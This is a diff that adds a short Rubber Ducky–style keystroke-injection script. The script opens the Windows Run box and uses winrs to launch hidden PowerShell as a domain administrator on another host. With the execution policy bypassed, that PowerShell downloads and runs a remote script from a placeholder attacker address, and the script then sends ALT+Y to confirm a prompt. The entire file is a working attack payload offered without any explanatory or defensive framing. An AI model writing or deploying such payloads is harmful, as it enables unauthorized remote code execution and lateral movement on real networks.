@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c winrs -r:192.168.1.50 -u:DOMAIN\Administrator powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString('http://#IP#:#PORT#/s.ps1'))
+ENTER
+DELAY 2500
+ALT y
